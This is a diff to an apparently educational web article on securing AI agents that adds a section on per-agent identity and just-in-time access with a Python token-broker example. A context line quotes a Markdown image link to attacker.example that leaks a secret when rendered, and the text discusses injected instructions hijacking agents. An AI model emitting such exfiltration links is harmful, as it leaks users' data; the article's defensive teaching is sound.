@@ -6,7 +6,9 @@ import '../how-llms-work/how-llms-work.css'
 import './safety.css'
 import { DataFlow, DegradationTable, PermissionTable } from './Diagrams'
 import { GuardrailDemo } from './GuardrailDemo'
+import { IdentityDemo } from './IdentityDemo'
 import { InjectionDemo } from './InjectionDemo'
+import { JitDemo } from './JitDemo'
 import { RedactionDemo } from './RedactionDemo'
 import { TrifectaDemo } from './TrifectaDemo'
 
@@ -155,6 +157,50 @@ def restore(text, found):
     return text
 `
 
+const BROKER = `
+import secrets, time
+from dataclasses import dataclass, asdict
+
+
+@dataclass(frozen=True)
+class Grant:
+    token: str
+    agent: str          # which agent: "support-agent"
+    run: str            # which run of it: "r_a19"
+    on_behalf_of: str   # which user started the task: "bob"
+    scopes: tuple[str, ...]
+    expires_at: float
+
+
+POLICY = {
+    # role: (scopes it may ever request, scopes that need a person to approve)
+    "support-agent": ({"crm:read", "email:send"}, {"email:send"}),
+    "billing-agent": ({"crm:read", "refund:issue"}, {"refund:issue"}),
+}
+ACTIVE: dict[str, Grant] = {}
+
+
+def request_access(agent, run, user, scopes, reason, minutes=10):
+    allowed, needs_approval = POLICY[agent]
+    if not set(scopes) <= allowed:
+        raise PermissionError(f"{agent} can never hold {set(scopes) - allowed}")
+    if set(scopes) & needs_approval and not ask_user(user, f"{agent} wants {scopes}: {reason}"):
+        raise PermissionError("The user declined.")
+    grant = Grant(secrets.token_urlsafe(24), agent, run, user, tuple(scopes), time.time() + minutes * 60)
+    ACTIVE[grant.token] = grant
+    audit_log("grant", reason=reason, **{k: v for k, v in asdict(grant).items() if k != "token"})
+    return grant.token  # handed to the tool for this one task
+
+
+def check(token, scope):
+    # Every tool server calls this before acting, and logs who did what for whom.
+    grant = ACTIVE.get(token)
+    if not grant or time.time() > grant.expires_at or scope not in grant.scopes:
+        raise PermissionError(f"No live grant for {scope}.")
+    audit_log("use", agent=grant.agent, run=grant.run, on_behalf_of=grant.on_behalf_of, scope=scope)
+    return grant
+`
+
 export function SafetyArticle() {
   return (
     <>
@@ -246,7 +292,7 @@ export function SafetyArticle() {
           Watch the side channels too. If your interface renders Markdown, an image link like{' '}
           <code>![](https://attacker.example/?d=SECRET)</code> sends data the moment the reply is displayed, without
           any tool call. Researchers have shown this against several chat products, which is why the output check in
-          section 3 strips links to unknown sites.
+          section 4 strips links to unknown sites.
         </p>
       </ArticleSection>
 
@@ -301,7 +347,62 @@ export function SafetyArticle() {
         </p>
       </ArticleSection>
 
-      <ArticleSection n={3} title="Guardrails">
+      <ArticleSection n={3} title="Agent identity and access">
+        <p>
+          Most agents today act with borrowed credentials: the user’s own login, or one API key shared by every agent
+          a team runs. That makes two things hard. You can’t limit what one agent may do without limiting all of them,
+          and when something goes wrong, the logs can’t tell you which agent did it.
+        </p>
+        <h3 className="sf-h3">Give every agent its own identity</h3>
+        <p>
+          Treat each agent like a service in your infrastructure, with an <Term id="agent-identity">identity</Term> of
+          its own. Every credential it uses, every tool call and every log line carries three things: which agent,
+          which run of that agent, and which person it is acting for. Then permissions attach to the identity (the
+          support agent can read the CRM and send email, never delete), rate limits and budgets can be set per agent,
+          a misbehaving agent can be switched off without touching the others, and the audit log answers “who did
+          this?” in one line:
+        </p>
+        <Figure>
+          <IdentityDemo />
+        </Figure>
+        <p>
+          The pieces already exist. Workload identity systems such as SPIFFE give each running service a verifiable
+          identity instead of a stored password. OAuth 2.0 token exchange (RFC 8693) can issue a token that says
+          “this agent, acting for this user”, with the agent named in an <code>act</code> claim, so a downstream API
+          sees both. MCP’s authorization spec builds on OAuth, so remote MCP servers can check the same tokens. And
+          the identity ties directly into tracing (Topic 10): tag every span with the agent and run, and one search
+          shows everything a given agent did.
+        </p>
+        <h3 className="sf-h3">Grant privileges at runtime, not all the time</h3>
+        <p>
+          Least privilege (section 2) decides <em>which</em> permissions an agent can have. The next step is deciding{' '}
+          <em>when</em> it has them. An agent with standing access holds every permission all day, including the hours
+          it sits idle or works on something unrelated, so whoever compromises it gets everything at once. With{' '}
+          <Term id="jit-access">just-in-time access</Term>, the agent starts with nothing. When a task needs a
+          permission, it asks a broker for one narrow scope, for this run, for a few minutes. The broker checks policy,
+          asks a person for the risky ones, issues a short-lived token and logs the grant. When the task ends or the
+          token expires, the access is gone.
+        </p>
+        <Figure>
+          <JitDemo />
+        </Figure>
+        <p>
+          This is how cloud platforms already handle people and services: AWS hands out temporary credentials through
+          its security token service, and a GitHub App gets installation tokens that expire after an hour and can be
+          limited to specific repositories and permissions. For agents it fits naturally, because the harness already
+          knows when a task starts and ends. A broker is a small amount of code in front of your tools:
+        </p>
+        <Figure>
+          <Code title="access_broker.py" lang="python" code={BROKER} />
+        </Figure>
+        <p>
+          Request reasons are worth keeping. An agent that has to say why it wants <code>email:send</code> leaves a
+          record a reviewer can check, and a run that asks for permissions its task shouldn’t need is a strong signal
+          that something, perhaps an injected instruction, has taken over.
+        </p>
+      </ArticleSection>
+
+      <ArticleSection n={4} title="Guardrails">
         <p>
           A <Term id="guardrail">guardrail</Term> is a check that runs in the harness around the model, whatever the
           model decides. No single check is reliable, so they come in layers, each catching a different kind of
@@ -345,7 +446,7 @@ export function SafetyArticle() {
         </p>
       </ArticleSection>
 
-      <ArticleSection n={4} title="Data privacy">
+      <ArticleSection n={5} title="Data privacy">
         <p>
           Every model call sends the model’s whole context to the provider: not just what the user typed, but every
           file, row, page and screenshot a tool returned. It is easy to forget that a <code>read_file</code> on a
@@ -386,7 +487,7 @@ export function SafetyArticle() {
         </p>
       </ArticleSection>
 
-      <ArticleSection n={5} title="Responsible deployment">
+      <ArticleSection n={6} title="Responsible deployment">
         <h3 className="sf-h3 sf-h3-first">Transparency with users</h3>
         <p>
           People should know when they are dealing with an AI, what it can do on their behalf, and what it did. Say
